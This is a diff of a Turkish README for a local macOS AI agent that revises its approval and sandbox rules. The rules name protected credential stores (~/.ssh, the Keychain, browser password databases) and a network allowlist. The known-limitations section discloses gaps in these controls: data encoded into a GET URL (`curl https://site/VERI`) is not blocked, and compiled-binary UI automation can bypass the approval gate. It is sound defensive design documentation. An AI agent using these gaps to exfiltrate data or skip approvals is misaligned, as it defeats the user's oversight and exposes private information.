@@ -35,24 +35,51 @@ ses/video, planlı görevler ve gerektiğinde ekrandaki herhangi bir uygulamayı
 
 ## Ne serbest, ne sorulur
 Serbest: okuma, arama, dosya oluşturma/düzenleme (üzerine yazmadan önce otomatik yedek `~/.yerelajan/yedek`),
-taşıma, Gmail taslağı, katılımcısız takvim etkinliği, belge/hesap/kod (ayrı dalda), uygulama/sekme açma, ekran kullanımı.
+taşıma, Gmail taslağı, katılımcısız takvim etkinliği, belge/hesap/kod (ayrı dalda), uygulama/sekme açma, ekran
+kullanımı, indirme (https'ten git clone, curl/wget GET, pip install, `npm install --ignore-scripts`, yt-dlp).
 
-Sorulur (tek merkezden): e-posta gönderme/yanıtlama/iletme, paylaşma, davetli etkinlik ve etkinlik değişikliği,
-silme (her zaman Çöp'e), `git push`, ağ üzerinden veri gönderen komutlar, sistem ayarı/disk/süreç komutları,
-Kestirme çalıştırma, ekranda Gönder/Sil/Öde/Giriş benzeri düğmeler, terminalden ya da Python'dan arayüz otomasyonu
-(AppleScript, erişilebilirlik API'si, sahte tuş/fare olayı, ekran yakalama; bunlar ekranın onay kapısını
-atlayabileceği için). Ekran kilitliyken ya da ekran koruyucu açıkken ajan ekranda iş yapmaz, sana bildirir. **Parola, kart, doğrulama kodu**: ajan yazmaz,
-kontrolü sana bırakır. Aynı kritik işlem 24 saat içinde tekrar istenirse "TEKRAR" diye uyarır; sonucu belirsiz
-kalan işlemi (ör. gönderirken bağlantı koptu) asla kendiliğinden yeniden denemez.
+Sorulur (tek merkezden, onay penceresinde komutun/alıcının tamamı görünür):
+- e-posta gönderme/yanıtlama/iletme, paylaşma, davetli ya da bildirim gönderen etkinlik, etkinlik değişikliği;
+- silme (her zaman Çöp'e; Gmail'de Çöp/Spam etiketi dahil), `git push`, geçmişi silen git işlemleri;
+- ağ üzerinden veri gönderen komutlar, sistem ayarı/disk/süreç komutları, Kestirme çalıştırma, betik/paket açma;
+- `brew install/upgrade/…`, docker/tmux/screen gibi komutu korumalı alanın dışında çalıştıran araçlar, Terminal'de
+  betik açma;
+- ekranda Gönder/Sil/Öde/Giriş benzeri düğmeler; terminalden ya da Python'dan arayüz otomasyonu (onay kapısını
+  atlayabileceği için);
+- kabuk/git ayar dosyalarına ve oturum açılışı (LaunchAgents) klasörüne yazma;
+- dışarıdan okunan bir içerikten (web, e-posta, dosya) sonra, sen "hatırla" demeden kalıcı hafızaya yazma;
+- terminalin `onayli` çalıştırması (aşağıya bak).
 
-Çekirdek koruma (komut ne olursa olsun): `~/.ssh`, Anahtar Zinciri, tarayıcı çerez/parola veritabanları, parola
-yöneticileri okunamaz; Belgeler/Masaüstü/İndirilenler/Resimler/iCloud'da terminalden silme yapılamaz.
+**Parola, kart, doğrulama kodu**: ajan yazmaz, kontrolü sana bırakır. Aynı kritik işlem 24 saat içinde (taslak/etkinlik
+gibi serbest işlem 30 dk içinde) aynen tekrar istenirse "TEKRAR" diye sorar. Sonucu belirsiz kalan ya da yarıda kesilen
+işlemi (ör. gönderirken bağlantı koptu) asla kendiliğinden yeniden denemez. Ekran kilitliyken ya da ekran koruyucu
+açıkken ekranda iş yapmaz; aynı anda iki görev ekranı süremez.
+
+Terminal çekirdek (sandbox) kuralları, komut nasıl yazılırsa yazılsın (`bash -c`, `python -c`, betik…):
+- Onaysız komut ana klasördeki kişisel alanlarda (Belgeler, Masaüstü, projeler, harici diskler, uygulama verileri)
+  **yeni dosya oluşturabilir ama mevcut dosyayı değiştiremez, silemez, üzerine taşıyamaz**; ajanın kendi dalındaki
+  (`ajan/…`) çalışma ağacı hariç. Dosya düzenleme yedekli `dosya_duzenle`/`dosya_yaz` araçlarıyla yapılır.
+- Onaysız komut ağa yalnız izin listesindeki biçimlerle çıkar: https adresine curl/wget GET (dosya okuyan seçenekler
+  hariç), https'ten yeni `git clone`, `pip install <paket>`, `npm install --ignore-scripts`, yt-dlp. Python/betik,
+  `npm install` (paket betikleri çalışır), `git pull`, bilinmeyen program ağa çıkamaz; DNS sorgusu da kapalıdır.
+- `kur && çalıştır` gibi basit zincirler adım adım çalışır: indirme adımı ağlı, kod çalıştıran adım ağsız.
+- `git clone` kullanıcı klasörüne de onaysız yapılabilir (izin yalnız komutun oluşturduğu yeni klasör için).
+  Senin mevcut depolarında `git status/log/diff` serbest; depoyu değiştiren git komutları (commit, merge, checkout,
+  pull…) sorulur. Kod işleri ayrı `ajan/` worktree'sinde serbest yapılır.
+- Bunlar bir işi engellerse ajan komutu `onayli=true` ile senin onayına sunar; onaylarsan kısıtsız çalışır.
+- Her durumda: `~/.ssh`, Anahtar Zinciri, tarayıcı çerez/parola veritabanları, parola yöneticileri, kabuk geçmişi
+  okunamaz; ajanın kendi kodu, ayarı, defteri ve yedekleri değiştirilemez; Belgeler/Masaüstü/İndirilenler/iCloud'da
+  silme yalnız Çöp'e taşıyarak yapılır. Anahtar/token/parola içeren ortam değişkenleri komutlara aktarılmaz.
+  Korunan klasörlerin üst klasörleri yeniden adlandırılamaz. Onaysız komut hiçbir depoya git kancası (`.git/hooks`)
+  yazamaz. Ajan worktree'sinden ana deponun dalları, ayarı ve kancaları değiştirilemez.
 
 ## Kurulum adımları (bir kez)
 1. **Google** (Gmail/Takvim/Drive/Docs/Sheets/Kişiler, Google'ın resmî MCP sunucuları üzerinden):
    Google Cloud'da "Desktop app" OAuth istemcisi oluştur (AI agent kullanımı işaretli), JSON'u indir, sonra
    `ajan google-bagla ~/Downloads/client_secret.json`. Belirteç Anahtar Zinciri'nde durur.
-2. **Raycast kısayolu**: yukarıdaki tablo.
+2. **Raycast kısayolu**: yukarıdaki tablo. Ekran görevlerinin ⌃Space'ten de çalışması için Sistem Ayarları →
+   Gizlilik ve Güvenlik → **Erişilebilirlik** ve **Ekran ve Sistem Ses Kaydı** listelerinde Raycast'i aç (terminalden
+   kullanıyorsan aynı izinler terminal uygulamanda, ör. Ghostty, gerekir).
 3. İsteğe bağlı `~/.yerelajan/ayar.json`:
    ```json
    {"hafiza_kasasi": "~/Obsidian/Kasa/Ajan",
@@ -70,7 +97,7 @@ Her konu bir not; gözlemler `- [kategori] olgu (tarih)`. Değişen bilginin esk
 parola/anahtar/kart/IBAN gibi bilgiler yazılmaz.
 
 ## Testler
-- `bin/gece-testi [tur]`: birim testleri + 23 uçtan uca senaryo (gerçek yerel model, sentetik veri, tüm onaylar
+- `bin/gece-testi [tur]`: 157 birim testi + 22 uçtan uca senaryo (gerçek yerel model, sentetik veri, tüm onaylar
   reddedilir, Google sahte sunucu, ekran yalnız FixtureApp'te). Rapor: `tests/sonuclar/<zaman>/rapor.md`.
 - Hızlı: `.venv/bin/python -I -m pytest tests/test_birim.py -q`
 
@@ -86,9 +113,16 @@ V1 (`~/YerelAjan-20261221`), V2 (`~/YerelAjan-V2`) ve oMLX ayarlarına dokunulma
   Retina ekranda bu tahmin ~70 pt şaşabildi. Bu yüzden görevde uygulamanın adını söylemek doğruluğu çok artırır.
 - Ekran görevleri kullanıcı fareye/klavyeye dokununca durur. Gece ya da ekran kilitliyken ekran işi yapılamaz
   (gözetimsiz testler bu senaryoları "atlandı" diye raporlar).
-- Terminalden arayüz otomasyonunun yakalanması metin ve betik incelemesine dayanır, çekirdek düzeyinde engel yok:
-  derlenmiş bir ikili dosyayla yapılan otomasyonu göremez.
+- Terminalden arayüz otomasyonunun yakalanması metin ve betik incelemesine dayanır: derlenmiş bir ikili dosyayla
+  yapılan otomasyonu göremez (çekirdek erişilebilirlik API'sini engelleyemiyor).
+- Kalan sızdırma yolu: model bir veriyi bilerek bir web adresinin içine yazarsa (ör. `curl https://site/VERI`) bu bir
+  GET isteğidir ve engellenmez; parola/anahtar/kart biçimindeki değerler süzülür, düz kişisel metin süzülemez.
+- Onaysız terminal komutu kişisel alanlarda yeni oluşturduğu dosyayı da ikinci kez açıp yazamaz (çekirdek "yeni"
+  ile "mevcut"u açılış anında ayırır); böyle araçlar `onayli` çalıştırma ister ya da çıktıyı geçici klasöre yazar.
 - Freefall odak bilinmediğinde Enter için gereksiz onay isteyebilir (beyin bu yüzden düğme adını tercih eder).
+- İptal (Ctrl-C) model akışını, terminal komutlarını ve ekran görevini anında keser; ffmpeg/whisper/Kestirme/tarayıcı
+  gibi uzun araç adımları ise o adım bitince durur. Açık bir onay penceresi iptalle kapanmaz (2 dk sonra kendiliğinden
+  "Vazgeç" sayılır).
 - Google bağlantısı kurulmadan Gmail/Takvim araçları görünmez; gerçek Google MCP sunucularıyla uçtan uca test
   henüz yapılmadı (sahte sunucuyla test edildi).
 - Zotero kurulu değil (araç hazır; Zotero açılınca çalışır). Docling eklenmedi (taranmış/karmaşık PDF'lerde
